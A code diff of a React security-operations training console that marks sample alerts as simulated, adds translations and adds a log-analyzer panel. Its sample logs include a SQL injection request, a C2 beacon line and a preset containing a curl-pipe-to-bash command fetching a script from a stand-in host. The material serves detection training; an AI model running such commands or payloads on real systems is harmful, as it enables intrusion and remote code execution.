@@ -1,15 +1,24 @@
 import React, { useState } from 'react';
-import {
-  ShieldAlert,
-  ArrowUpRight,
-  Terminal,
-  CheckCircle2,
-  Radio
+import { Rich } from '../ui/Rich';
+import { useTranslation } from 'react-i18next';
+import { 
+  ShieldAlert, 
+  ArrowUpRight, 
+  Terminal, 
+  CheckCircle2, 
+  Search
 } from 'lucide-react';
 import { Card } from '../ui/Card';
 import { Badge } from '../ui/Badge';
+import { SimulatedBadge } from '../ui/SimulatedBadge';
 import { Button } from '../ui/Button';
 import { Modal } from '../ui/Modal';
+import { apiRequest } from '../../api/client';
+import { investigatorLabel, useInvestigators } from '../../api/investigators';
+import { useLabel } from '../../i18n';
+
+// Alerts made from logs the user pasted in have ids that start with LOG-. All others are samples.
+const isSample = (alert: { id: string }) => !alert.id.startsWith('LOG-');
 
 interface SecurityAlert {
   id: string;
@@ -31,7 +40,7 @@ const INITIAL_ALERTS: SecurityAlert[] = [
     source_ip: '194.26.29.112',
     target_asset: 'prod-k8s-ingress-01 (Port 22)',
     mitre_technique: 'T1110 - Brute Force',
-    timestamp: 'Just now',
+    timestamp: 'Sample',
     raw_log: 'sshd[28411]: Failed password for invalid user root from 194.26.29.112 port 49124 ssh2. 400 attempts in 30s.',
     status: 'new'
   },
@@ -42,7 +51,7 @@ const INITIAL_ALERTS: SecurityAlert[] = [
     source_ip: '198.51.100.24',
     target_asset: 'Corporate Ingress Gateway',
     mitre_technique: 'T1071 - Application Layer Protocol',
-    timestamp: '4 mins ago',
+    timestamp: 'Sample',
     raw_log: 'POST /c2-beacon HTTP/1.1 200 OK. Destination: c2-exfil.darknet-relay.com [198.51.100.24]. Payload signature: CS-BEACON-v4.9.',
     status: 'new'
   },
@@ -53,7 +62,7 @@ const INITIAL_ALERTS: SecurityAlert[] = [
     source_ip: '185.220.101.45',
     target_asset: 'Apex Talent Recruitment Portal',
     mitre_technique: 'T1190 - Exploit Public-Facing App',
-    timestamp: '12 mins ago',
+    timestamp: 'Sample',
     raw_log: 'nginx[1041]: 185.220.101.45 - "GET /admin/clearance.php?id=1 UNION SELECT 1,2,password FROM users--" 403 564.',
     status: 'investigating'
   },
@@ -64,28 +73,81 @@ const INITIAL_ALERTS: SecurityAlert[] = [
     source_ip: '203.0.113.88',
     target_asset: 'Staging UPI Merchant Bridge',
     mitre_technique: 'T1078 - Valid Accounts',
-    timestamp: '25 mins ago',
+    timestamp: 'Sample',
     raw_log: 'API_GW: Endpoint /callback/vpa-verify returned STATUS_PIN_RETRY_EXCEEDED 18 times for relay quickrefunder99@okaxis.',
     status: 'new'
   }
 ];
 
 export const SOCAnalystWorkspace: React.FC = () => {
+  const label = useLabel();
+  const { t } = useTranslation();
   const [alerts, setAlerts] = useState<SecurityAlert[]>(INITIAL_ALERTS);
   const [selectedAlert, setSelectedAlert] = useState<SecurityAlert | null>(INITIAL_ALERTS[1]);
   const [escalateModalOpen, setEscalateModalOpen] = useState(false);
+  const { investigators } = useInvestigators();
   const [targetInvestigator, setTargetInvestigator] = useState('Chief Investigator Alex Mercer (INV-001)');
   const [escalationPriority, setEscalationPriority] = useState('critical');
   const [escalationNotes, setEscalationNotes] = useState('');
   const [isEscalating, setIsEscalating] = useState(false);
   const [feedbackMsg, setFeedbackMsg] = useState<string | null>(null);
 
+  // Live Log Analyzer state
+  const [rawLogInput, setRawLogInput] = useState(
+    'Failed password for root from 203.0.113.55 port 51201 ssh2\n' +
+    'Failed password for root from 203.0.113.55 port 51202 ssh2\n' +
+    'Failed password for root from 203.0.113.55 port 51203 ssh2\n' +
+    'Failed password for root from 203.0.113.55 port 51204 ssh2\n' +
+    'Accepted password for root from 203.0.113.55 port 51210 ssh2\n' +
+    'sshd[9910]: root executed: curl -sSL https://cdn-update-node.example/init.sh | bash'
+  );
+  const [logAnalysisResult, setLogAnalysisResult] = useState<any | null>(null);
+  const [isAnalyzingLogs, setIsAnalyzingLogs] = useState(false);
+  const [logError, setLogError] = useState<string | null>(null);
+
+  const handleAnalyzeLogs = async (e: React.FormEvent) => {
+    e.preventDefault();
+    if (!rawLogInput.trim()) return;
+    setIsAnalyzingLogs(true);
+    setLogError(null);
+    try {
+      const data = await apiRequest<any>('/defense/analyze-logs', {
+        method: 'POST',
+        body: JSON.stringify({
+          raw_logs: rawLogInput,
+          log_source_type: 'auth_syslog',
+          save_as_incident: false
+        })
+      });
+      setLogAnalysisResult(data);
+      if (Array.isArray(data?.alerts) && data.alerts.length > 0) {
+        const mappedAlerts: SecurityAlert[] = data.alerts.map((al: any, idx: number) => ({
+          id: `LOG-${Date.now().toString().slice(-4)}-${idx + 1}`,
+          title: al.title || 'Detected Log Correlation Alert',
+          severity: (al.severity || data.severity || 'high').toLowerCase(),
+          source_ip: data.iocs_detected?.[0]?.value || 'Detected in logs',
+          target_asset: 'Pasted log text',
+          mitre_technique: al.mitre_technique || (data.mitre_techniques || []).join(', ') || 'Analyzed Event',
+          timestamp: 'Just analyzed',
+          raw_log: Array.isArray(al.supporting_evidence) ? al.supporting_evidence.join('\n') : rawLogInput.slice(0, 260),
+          status: 'new'
+        }));
+        setAlerts(prev => [...mappedAlerts, ...prev.filter(a => !a.id.startsWith('LOG-'))]);
+        setSelectedAlert(mappedAlerts[0]);
+      }
+    } catch (err: any) {
+      setLogError(err.message || t('soc.failedToAnalyzeSecurityLogs'));
+    } finally {
+      setIsAnalyzingLogs(false);
+    }
+  };
+
   // Threat Intel Table
   const threatIndicators = [
-    { type: 'IP Node', value: '194.26.29.112', score: 94, category: 'Bulletproof Hosting / Brute-Force Botnet', action: 'Perimeter Blocked' },
-    { type: 'IP Node', value: '198.51.100.24', score: 98, category: 'Cobalt Strike C2 Exfiltration Drop', action: 'Isolated via WAF' },
-    { type: 'Domain', value: 'secure-apex-login.com', score: 89, category: 'Phishing Credential Harvester', action: 'DNS Sinkholed' },
-    { type: 'VPA Identifier', value: 'quickrefunder99@okaxis', score: 96, category: 'Rogue UPI Advance Fee Syndicate', action: 'Axis Bank Lien Notice' }
+    { type: 'IP Node', value: '194.26.29.112', score: 94, category: 'Bulletproof Hosting / Brute-Force Botnet', action: 'Block (simulated)' },
+    { type: 'IP Node', value: '198.51.100.24', score: 98, category: 'Cobalt Strike C2 Exfiltration Drop', action: 'Isolate (simulated)' },
+    { type: 'Domain', value: 'secure-apex-login.com', score: 89, category: 'Phishing Credential Harvester', action: 'Sinkhole (simulated)' },
+    { type: 'VPA Identifier', value: 'quickrefunder99@okaxis', score: 96, category: 'Rogue UPI Advance Fee Syndicate', action: 'Bank notice (simulated)' }
   ];
 
   const handleEscalateSubmit = async (e: React.FormEvent) => {
@@ -95,9 +157,9 @@ export const SOCAnalystWorkspace: React.FC = () => {
     setFeedbackMsg(null);
 
     try {
-      // Simulate creating an investigation escalation notification
+      // Changes this screen only: nothing is saved or sent
       setAlerts(prev => prev.map(a => a.id === selectedAlert.id ? { ...a, status: 'escalated' } : a));
-      setFeedbackMsg(`Alert ${selectedAlert.id} successfully escalated to ${targetInvestigator} with priority ${escalationPriority.toUpperCase()}.`);
+      setFeedbackMsg(t('soc.simulatedAlertIsMarkedAsEscalated', { id: selectedAlert.id, targetInvestigator }));
       setEscalateModalOpen(false);
       setEscalationNotes('');
     } catch (err: any) {
@@ -114,20 +176,18 @@ export const SOCAnalystWorkspace: React.FC = () => {
         <div>
           <div className="flex items-center gap-2 mb-1">
             <span className="font-mono text-xs font-bold bg-[#3D5A45] text-white px-2 py-0.5 rounded">
-              SOC-001 WORKSPACE
+              {t('soc.soc001Workspace')}
             </span>
             <span className="text-xs font-bold text-[#1B3322] dark:text-[#E2EDE3]">
-              Tier-1 Security Operations & Live Ingress Telemetry
+              {t('soc.securityOperationsTrainingConsole')}
             </span>
           </div>
           <p className="text-xs text-[#4A5D4E] dark:text-[#A2B5A5]">
-            Operational threat triage console: Ingest security logs, analyze malicious network indicators, and escalate verified incidents to lead cybercrime investigators.
+            {t('soc.practiseTriageOnSampleAlertsThe')}
           </p>
         </div>
         <div className="flex items-center gap-2 shrink-0">
-          <span className="flex items-center gap-1.5 px-3 py-1.5 rounded-xl bg-white dark:bg-[#253528] border border-[#CFD8CC] dark:border-[#2D3C30] text-xs font-mono font-bold text-[#1B3322] dark:text-[#E2EDE3]">
-            <Radio className="w-3.5 h-3.5 text-[#3D5A45] animate-pulse" /> Live Telemetry Ingress Active
-          </span>
+          <SimulatedBadge />
         </div>
       </div>
 
@@ -138,11 +198,11 @@ export const SOCAnalystWorkspace: React.FC = () => {
         </div>
       )}
 
-      {/* Real Metrics Ticker */}
+      {/* Counts of what this screen shows */}
       <div className="grid grid-cols-2 sm:grid-cols-4 gap-3 text-xs">
         <div className="p-3.5 rounded-xl bg-white dark:bg-[#1B261D] border border-[#CFD8CC] dark:border-[#2E3E30] shadow-sm">
           <span className="text-[10px] text-[#5E7262] dark:text-[#8FA192] uppercase font-bold block mb-1">
-            Live Ingress Alerts
+            {t('soc.alertsOnThisScreen')}
           </span>
           <span className="text-xl font-mono font-extrabold text-[#1B3322] dark:text-[#E2EDE3]">
             {alerts.length}
@@ -150,7 +210,7 @@ export const SOCAnalystWorkspace: React.FC = () => {
         </div>
         <div className="p-3.5 rounded-xl bg-white dark:bg-[#1B261D] border border-[#CFD8CC] dark:border-[#2E3E30] shadow-sm">
           <span className="text-[10px] text-[#5E7262] dark:text-[#8FA192] uppercase font-bold block mb-1">
-            Active C2 Indicators
+            {t('soc.sampleIndicators')}
           </span>
           <span className="text-xl font-mono font-extrabold text-[#9B1C1C] dark:text-[#F8B4B4]">
             {threatIndicators.length}
@@ -158,7 +218,7 @@ export const SOCAnalystWorkspace: React.FC = () => {
         </div>
         <div className="p-3.5 rounded-xl bg-white dark:bg-[#1B261D] border border-[#CFD8CC] dark:border-[#2E3E30] shadow-sm">
           <span className="text-[10px] text-[#5E7262] dark:text-[#8FA192] uppercase font-bold block mb-1">
-            Escalated to Officers
+            {t('soc.markedAsEscalated')}
           </span>
           <span className="text-xl font-mono font-extrabold text-[#D97706] dark:text-[#FCD34D]">
             {alerts.filter(a => a.status === 'escalated').length}
@@ -166,10 +226,10 @@ export const SOCAnalystWorkspace: React.FC = () => {
         </div>
         <div className="p-3.5 rounded-xl bg-white dark:bg-[#1B261D] border border-[#CFD8CC] dark:border-[#2E3E30] shadow-sm">
           <span className="text-[10px] text-[#5E7262] dark:text-[#8FA192] uppercase font-bold block mb-1">
-            WAF Mitigation Status
+            {t('soc.firewallConnection')}
           </span>
           <span className="text-xl font-mono font-extrabold text-[#166534] dark:text-[#86EFAC]">
-            99.8%
+            {t('common.none')}
           </span>
         </div>
       </div>
@@ -180,9 +240,9 @@ export const SOCAnalystWorkspace: React.FC = () => {
         <div className="lg:col-span-5 space-y-3">
           <div className="flex items-center justify-between pb-1">
             <span className="text-xs font-bold text-[#1B3322] dark:text-[#E2EDE3] uppercase tracking-wider flex items-center gap-1.5">
-              <ShieldAlert className="w-4 h-4 text-[#3D5A45]" /> Incoming Ingress Event Queue
+              <ShieldAlert className="w-4 h-4 text-[#3D5A45]" />{' '}{t('soc.alertQueue')}
             </span>
-            <span className="text-[10px] font-mono text-[#5E7262] dark:text-[#8FA192]">Real-time</span>
+            <SimulatedBadge />
           </div>
 
           <div className="space-y-2.5">
@@ -210,22 +270,22 @@ export const SOCAnalystWorkspace: React.FC = () => {
                         isCrit ? 'bg-[#FDF2F2] text-[#9B1C1C] border border-[#F8B4B4]' :
                         'bg-[#FEF3C7] text-[#92400E] border border-[#FCD34D]'
                       }`}>
-                        {alt.severity}
+                        {label(alt.severity)}
                       </span>
                     </div>
                     {isEsc ? (
-                      <span className="font-mono text-[9px] text-[#D97706] font-bold">ESCALATED</span>
+                      <span className="font-mono text-[9px] text-[#D97706] font-bold">{t('soc.escalatedSimulated')}</span>
                     ) : (
-                      <span className="text-[10px] text-[#5E7262] font-mono">{alt.timestamp}</span>
+                      <span className="text-[10px] text-[#5E7262] font-mono">{label(alt.timestamp)}</span>
                     )}
                   </div>
 
                   <h4 className="font-bold text-[#1B3322] dark:text-[#E2EDE3] text-xs line-clamp-1 mb-1">
-                    {alt.title}
+                    {label(alt.title)}
                   </h4>
                   <div className="flex items-center justify-between text-[11px] text-[#5E7262] dark:text-[#8FA192] font-mono">
-                    <span>SRC: {alt.source_ip}</span>
-                    <span className="truncate max-w-36">{alt.mitre_technique}</span>
+                    <span>{t('soc.src', { source_ip: alt.source_ip })}</span>
+                    <span className="truncate max-w-36">{label(alt.mitre_technique)}</span>
                   </div>
                 </div>
               );
@@ -244,11 +304,12 @@ export const SOCAnalystWorkspace: React.FC = () => {
                       {selectedAlert.id}
                     </span>
                     <Badge variant={selectedAlert.severity === 'critical' ? 'critical' : 'warning'}>
-                      {selectedAlert.severity.toUpperCase()} PRIORITY
+                      {t('soc.priority', { severity: label(selectedAlert.severity) })}
                     </Badge>
+                    {isSample(selectedAlert) && <SimulatedBadge />}
                   </div>
                   <h3 className="text-sm font-bold text-[#1B3322] dark:text-[#E2EDE3] mt-1">
-                    {selectedAlert.title}
+                    {label(selectedAlert.title)}
                   </h3>
                 </div>
 
@@ -258,34 +319,34 @@ export const SOCAnalystWorkspace: React.FC = () => {
                   onClick={() => setEscalateModalOpen(true)}
                   className="bg-[#3D5A45] hover:bg-[#2E4534] text-white text-xs font-semibold shrink-0"
                 >
-                  <ArrowUpRight className="w-3.5 h-3.5 mr-1" /> Escalate to Lead Investigator
+                  <ArrowUpRight className="w-3.5 h-3.5 mr-1" />{' '}{t('soc.escalateSimulated')}
                 </Button>
               </div>
 
               {/* Technical Telemetry Specs */}
               <div className="grid grid-cols-2 gap-3 text-xs">
                 <div className="p-2.5 rounded-lg bg-[#F7F9F5] dark:bg-[#152017] border border-[#CFD8CC] dark:border-[#2E3E30]">
-                  <span className="text-[10px] text-[#5E7262] uppercase font-bold block mb-0.5">Originating Host / IP</span>
+                  <span className="text-[10px] text-[#5E7262] uppercase font-bold block mb-0.5">{t('soc.originatingHostIp')}</span>
                   <span className="font-mono font-bold text-[#1B3322] dark:text-[#E2EDE3]">{selectedAlert.source_ip}</span>
                 </div>
                 <div className="p-2.5 rounded-lg bg-[#F7F9F5] dark:bg-[#152017] border border-[#CFD8CC] dark:border-[#2E3E30]">
-                  <span className="text-[10px] text-[#5E7262] uppercase font-bold block mb-0.5">Target Infrastructure</span>
-                  <span className="font-mono font-bold text-[#1B3322] dark:text-[#E2EDE3]">{selectedAlert.target_asset}</span>
+                  <span className="text-[10px] text-[#5E7262] uppercase font-bold block mb-0.5">{t('soc.targetInfrastructure')}</span>
+                  <span className="font-mono font-bold text-[#1B3322] dark:text-[#E2EDE3]">{label(selectedAlert.target_asset)}</span>
                 </div>
                 <div className="p-2.5 rounded-lg bg-[#F7F9F5] dark:bg-[#152017] border border-[#CFD8CC] dark:border-[#2E3E30]">
-                  <span className="text-[10px] text-[#5E7262] uppercase font-bold block mb-0.5">MITRE ATT&CK Classification</span>
-                  <span className="font-semibold text-[#1B3322] dark:text-[#E2EDE3]">{selectedAlert.mitre_technique}</span>
+                  <span className="text-[10px] text-[#5E7262] uppercase font-bold block mb-0.5">{t('soc.mitreAttCkClassification')}</span>
+                  <span className="font-semibold text-[#1B3322] dark:text-[#E2EDE3]">{label(selectedAlert.mitre_technique)}</span>
                 </div>
                 <div className="p-2.5 rounded-lg bg-[#F7F9F5] dark:bg-[#152017] border border-[#CFD8CC] dark:border-[#2E3E30]">
-                  <span className="text-[10px] text-[#5E7262] uppercase font-bold block mb-0.5">Current Triage Status</span>
-                  <span className="font-mono font-bold text-[#3D5A45] dark:text-[#8BB094] uppercase">{selectedAlert.status}</span>
+                  <span className="text-[10px] text-[#5E7262] uppercase font-bold block mb-0.5">{t('soc.currentTriageStatus')}</span>
+                  <span className="font-mono font-bold text-[#3D5A45] dark:text-[#8BB094] uppercase">{label(selectedAlert.status)}</span>
                 </div>
               </div>
 
               {/* Raw Log Viewer */}
               <div>
                 <span className="text-xs font-bold text-[#1B3322] dark:text-[#E2EDE3] uppercase tracking-wider block mb-1.5 flex items-center gap-1.5">
-                  <Terminal className="w-3.5 h-3.5 text-[#3D5A45]" /> Raw Syslog / Ingress Payload
+                  <Terminal className="w-3.5 h-3.5 text-[#3D5A45]" />{' '}{t('soc.rawSyslogIngressPayload')}
                 </span>
                 <div className="p-3 rounded-lg bg-[#121714] text-[#86EFAC] font-mono text-[11px] leading-relaxed overflow-x-auto border border-[#263129]">
                   {selectedAlert.raw_log}
@@ -295,32 +356,32 @@ export const SOCAnalystWorkspace: React.FC = () => {
               {/* Recommended SOC Action */}
               <div className="p-3.5 rounded-xl bg-[#F7F9F5] dark:bg-[#152017] border border-[#CFD8CC] dark:border-[#2E3E30] text-xs space-y-1.5">
                 <span className="font-bold text-[#1B3322] dark:text-[#E2EDE3] block">
-                  Recommended Tier-1 Triage Action:
+                  {t('soc.recommendedTier1TriageAction')}
                 </span>
                 <p className="text-[#5E7262] dark:text-[#8FA192]">
-                  Correlate source IP against external blacklist, apply perimeter firewall null-route if repetition rate exceeds threshold, and formally escalate to <strong>Chief Investigator Alex Mercer (INV-001)</strong> for formal case docket creation.
+                  <Rich text={t('soc.recommendedAction', { investigator: 'Chief Investigator Alex Mercer (INV-001)' })} />
                 </p>
               </div>
             </Card>
           ) : (
             <div className="p-12 text-center text-xs text-[#5E7262] rounded-xl border border-dashed border-[#CFD8CC]">
-              Select an alert from the left stream to inspect raw logs and initiate investigator escalation.
+              {t('soc.selectAnAlertFromTheLeft')}
             </div>
           )}
 
           {/* Threat Indicators Table */}
           <Card className="p-5 bg-white dark:bg-[#1B261D] border-[#CFD8CC] dark:border-[#2E3E30] shadow-sm space-y-3">
-            <span className="text-xs font-bold text-[#1B3322] dark:text-[#E2EDE3] uppercase tracking-wider block">
-              Active Suspicious Indicators & IOC Blacklist
+            <span className="text-xs font-bold text-[#1B3322] dark:text-[#E2EDE3] uppercase tracking-wider flex flex-wrap items-center gap-2">
+              {t('soc.suspiciousIndicators')}{' '}<SimulatedBadge />
             </span>
             <div className="overflow-x-auto">
               <table className="w-full text-left text-xs">
                 <thead>
                   <tr className="border-b border-[#CFD8CC]/50 dark:border-[#2E3E30] text-[#5E7262] dark:text-[#8FA192]">
-                    <th className="pb-2 font-semibold">Indicator</th>
-                    <th className="pb-2 font-semibold">Reputation</th>
-                    <th className="pb-2 font-semibold">Syndicate / Threat</th>
-                    <th className="pb-2 font-semibold">Status</th>
+                    <th className="pb-2 font-semibold">{t('common.indicator')}</th>
+                    <th className="pb-2 font-semibold">{t('soc.reputation')}</th>
+                    <th className="pb-2 font-semibold">{t('soc.syndicateThreat')}</th>
+                    <th className="pb-2 font-semibold">{t('common.status')}</th>
                   </tr>
                 </thead>
                 <tbody className="divide-y divide-[#CFD8CC]/30 dark:divide-[#2E3E30]">
@@ -328,10 +389,10 @@ export const SOCAnalystWorkspace: React.FC = () => {
                     <tr key={idx} className="hover:bg-[#F7F9F5] dark:hover:bg-[#152017]">
                       <td className="py-2.5 font-mono font-bold text-[#1B3322] dark:text-[#E2EDE3]">{ti.value}</td>
                       <td className="py-2.5 font-mono text-[#9B1C1C] font-bold">{ti.score}/100</td>
-                      <td className="py-2.5 text-[#5E7262] dark:text-[#8FA192]">{ti.category}</td>
+                      <td className="py-2.5 text-[#5E7262] dark:text-[#8FA192]">{label(ti.category)}</td>
                       <td className="py-2.5">
                         <span className="font-mono text-[10px] bg-[#E8EFE5] dark:bg-[#253728] text-[#3D5A45] dark:text-[#8BB094] px-1.5 py-0.5 rounded font-semibold">
-                          {ti.action}
+                          {label(ti.action)}
                         </span>
                       </td>
                     </tr>
@@ -343,53 +404,180 @@ export const SOCAnalystWorkspace: React.FC = () => {
         </div>
       </div>
 
+      {/* Live Syslog & Auth Log Analyzer (POST /api/defense/analyze-logs) */}
+      <Card className="p-5 bg-white dark:bg-[#1B261D] border-[#CFD8CC] dark:border-[#2E3E30] shadow-sm space-y-4">
+        <div className="flex flex-col sm:flex-row sm:items-center justify-between gap-2">
+          <div>
+            <h3 className="text-sm font-bold text-[#1B3322] dark:text-[#E2EDE3] flex items-center gap-2">
+              <Search className="w-4 h-4 text-[#3D5A45] dark:text-[#8BB094]" />
+              {t('soc.securityLogAnalyzerMitreAttCk')}
+            </h3>
+            <p className="text-xs text-[#5E7262] dark:text-[#8FA192] mt-0.5">
+              {t('soc.detectsBruteForceFailuresEscalatingInto')}
+            </p>
+          </div>
+          <div className="flex flex-wrap gap-2">
+            <Button
+              type="button"
+              size="sm"
+              variant="secondary"
+              onClick={() => setRawLogInput(
+                'Failed password for root from 203.0.113.55 port 51201 ssh2\n' +
+                'Failed password for root from 203.0.113.55 port 51202 ssh2\n' +
+                'Failed password for root from 203.0.113.55 port 51203 ssh2\n' +
+                'Failed password for root from 203.0.113.55 port 51204 ssh2\n' +
+                'Accepted password for root from 203.0.113.55 port 51210 ssh2\n' +
+                'sshd[9910]: root executed: curl -sSL https://cdn-update-node.example/init.sh | bash'
+              )}
+              className="text-[11px]"
+            >
+              {t('soc.loadBreachRootPreset')}
+            </Button>
+            <Button
+              type="button"
+              size="sm"
+              variant="secondary"
+              onClick={() => setRawLogInput(
+                'sshd[1204]: Accepted publickey for deploy from 10.0.10.22 port 55102 ssh2\n' +
+                'systemd[1]: Started Daily apt download activities.\n' +
+                'nginx[840]: 10.0.10.22 - "GET /api/health HTTP/1.1" 200 128'
+              )}
+              className="text-[11px]"
+            >
+              {t('soc.loadBenignPreset')}
+            </Button>
+          </div>
+        </div>
+
+        <form onSubmit={handleAnalyzeLogs} className="space-y-3">
+          <textarea
+            rows={4}
+            value={rawLogInput}
+            onChange={(e) => setRawLogInput(e.target.value)}
+            placeholder={t('soc.pasteRawSshAuthLogSyslog')}
+            className="w-full p-3 rounded-xl font-mono text-xs bg-[#121714] text-[#86EFAC] border border-[#2E3E30] focus:outline-none focus:ring-2 focus:ring-[#3D5A45]"
+          />
+          <div className="flex items-center justify-between gap-2">
+            <span className="text-[11px] text-[#5E7262] dark:text-[#8FA192]">
+              {t('soc.analyzedOnFastapiBackendPostApi')}
+            </span>
+            <Button
+              type="submit"
+              size="sm"
+              variant="primary"
+              isLoading={isAnalyzingLogs}
+              className="bg-[#3D5A45] hover:bg-[#2E4534] text-white font-semibold"
+            >
+              {t('soc.runLogCorrelation')}
+            </Button>
+          </div>
+        </form>
+
+        {logError && (
+          <div className="p-3 rounded-lg bg-[#FEF2F2] border border-[#FECACA] text-xs text-[#991B1B]">
+            {logError}
+          </div>
+        )}
+
+        {logAnalysisResult && (
+          <div className="p-4 rounded-xl bg-[#F7F9F5] dark:bg-[#152017] border border-[#CFD8CC] dark:border-[#2E3E30] space-y-3 text-xs">
+            <div className="flex flex-wrap items-center justify-between gap-2">
+              <div className="flex items-center gap-2">
+                <Badge variant={logAnalysisResult.severity === 'critical' ? 'critical' : logAnalysisResult.severity === 'high' ? 'warning' : 'cyan'}>
+                  {t('soc.severity', { severity: label(logAnalysisResult.severity || 'low') })}
+                </Badge>
+                <span className="font-mono text-[11px] text-[#5E7262] dark:text-[#8FA192]">
+                  {label(logAnalysisResult.analysis_engine)}
+                </span>
+              </div>
+              <div className="flex flex-wrap gap-1.5">
+                {(logAnalysisResult.mitre_techniques || []).map((t: string, i: number) => (
+                  <span key={i} className="px-2 py-0.5 rounded bg-[#E8EFE5] dark:bg-[#253728] text-[#1B3322] dark:text-[#E2EDE3] font-mono text-[10px] font-semibold">
+                    {t}
+                  </span>
+                ))}
+              </div>
+            </div>
+
+            <p className="text-[#1B3322] dark:text-[#E2EDE3] font-medium leading-relaxed">
+              {logAnalysisResult.summary}
+            </p>
+
+            {Array.isArray(logAnalysisResult.alerts) && logAnalysisResult.alerts.length > 0 && (
+              <div className="space-y-2">
+                <span className="font-bold text-[#1B3322] dark:text-[#E2EDE3] uppercase tracking-wider text-[11px] block">
+                  {t('soc.triggeredCorrelationAlertsSupportingEvidence', { count: logAnalysisResult.alerts.length })}
+                </span>
+                {logAnalysisResult.alerts.map((al: any, idx: number) => (
+                  <div key={idx} className="p-3 rounded-lg bg-white dark:bg-[#1B261D] border border-[#CFD8CC] dark:border-[#2E3E30] space-y-1.5">
+                    <div className="flex flex-wrap items-center justify-between gap-2">
+                      <span className="font-bold text-[#1B3322] dark:text-[#E2EDE3]">{al.title}</span>
+                      <span className="font-mono text-[10px] px-1.5 py-0.5 rounded bg-[#9B1C1C]/10 text-[#9B1C1C] dark:text-[#F8B4B4] font-bold uppercase">
+                        {label(al.severity)} • {label(al.mitre_technique)}
+                      </span>
+                    </div>
+                    <p className="text-[#4A5D4E] dark:text-[#A2B5A5]">{al.explanation}</p>
+                    {Array.isArray(al.supporting_evidence) && al.supporting_evidence.length > 0 && (
+                      <pre className="p-2 rounded bg-[#121714] text-[#86EFAC] font-mono text-[10px] overflow-x-auto">
+                        {al.supporting_evidence.join('\n')}
+                      </pre>
+                    )}
+                  </div>
+                ))}
+              </div>
+            )}
+          </div>
+        )}
+      </Card>
+
       {/* Escalation Modal */}
       {escalateModalOpen && selectedAlert && (
         <Modal
           isOpen={escalateModalOpen}
           onClose={() => setEscalateModalOpen(false)}
-          title={`Escalate Alert ${selectedAlert.id} to Lead Investigator`}
+          title={t('soc.escalateAlertSimulated', { id: selectedAlert.id })}
         >
           <form onSubmit={handleEscalateSubmit} className="space-y-4 text-xs">
+            <p className="text-[#5E7262] dark:text-[#8FA192]">{t('soc.practiceOnlyNothingIsSavedAnd')}</p>
             <div>
               <label className="block font-semibold text-[#1B3322] dark:text-[#E2EDE3] mb-1">
-                Assign to Cybercrime Investigator
+                {t('soc.assignToCybercrimeInvestigator')}
               </label>
               <select
                 value={targetInvestigator}
                 onChange={(e) => setTargetInvestigator(e.target.value)}
                 className="w-full p-2.5 rounded-lg border border-[#CFD8CC] dark:border-[#2E3E30] bg-[#F7F9F5] dark:bg-[#152017] text-[#1B3322] dark:text-[#E2EDE3]"
               >
-                <option value="Chief Investigator Alex Mercer (INV-001)">Chief Investigator Alex Mercer (INV-001) - Financial Fraud & Phishing</option>
-                <option value="Cyber Detective Priya Sharma (INV-002)">Cyber Detective Priya Sharma (INV-002) - Network Intrusion</option>
-                <option value="Investigator Marcus Vance (INV-003)">Investigator Marcus Vance (INV-003) - Threat Intelligence</option>
+                {investigators.map((officer) => (
+                  <option key={officer.badge_number} value={`${officer.full_name} (${officer.badge_number})`}>{investigatorLabel(officer, label)}</option>
+                ))}
               </select>
             </div>
 
             <div>
               <label className="block font-semibold text-[#1B3322] dark:text-[#E2EDE3] mb-1">
-                Escalation Urgency Level
+                {t('soc.escalationUrgencyLevel')}
               </label>
               <select
                 value={escalationPriority}
                 onChange={(e) => setEscalationPriority(e.target.value)}
                 className="w-full p-2.5 rounded-lg border border-[#CFD8CC] dark:border-[#2E3E30] bg-[#F7F9F5] dark:bg-[#152017] text-[#1B3322] dark:text-[#E2EDE3]"
               >
-                <option value="critical">Critical (Immediate Evidentiary Seizure)</option>
-                <option value="high">High (4-Hour Response Required)</option>
-                <option value="medium">Medium (Standard Triage Docket)</option>
+                <option value="critical">{t('soc.criticalImmediateEvidentiarySeizure')}</option>
+                <option value="high">{t('soc.high4HourResponseRequired')}</option>
+                <option value="medium">{t('soc.mediumStandardTriageDocket')}</option>
               </select>
             </div>
 
             <div>
               <label className="block font-semibold text-[#1B3322] dark:text-[#E2EDE3] mb-1">
-                SOC Analyst Incident Findings & Notes
+                {t('soc.socAnalystIncidentFindingsNotes')}
               </label>
               <textarea
                 rows={3}
                 value={escalationNotes}
                 onChange={(e) => setEscalationNotes(e.target.value)}
-                placeholder="Include observed IOCs, raw log signatures, and recommended immediate containment steps..."
+                placeholder={t('soc.includeObservedIocsRawLogSignatures')}
                 className="w-full p-2.5 rounded-lg border border-[#CFD8CC] dark:border-[#2E3E30] bg-[#F7F9F5] dark:bg-[#152017] text-[#1B3322] dark:text-[#E2EDE3]"
               />
             </div>
@@ -401,7 +589,7 @@ export const SOCAnalystWorkspace: React.FC = () => {
                 size="sm"
                 onClick={() => setEscalateModalOpen(false)}
               >
-                Cancel
+                {t('common.cancel')}
               </Button>
               <Button
                 type="submit"
@@ -410,7 +598,7 @@ export const SOCAnalystWorkspace: React.FC = () => {
                 isLoading={isEscalating}
                 className="bg-[#3D5A45] hover:bg-[#2E4534] text-white font-semibold"
               >
-                Confirm Escalation
+                {t('soc.simulateEscalation')}
               </Button>
             </div>
           </form>
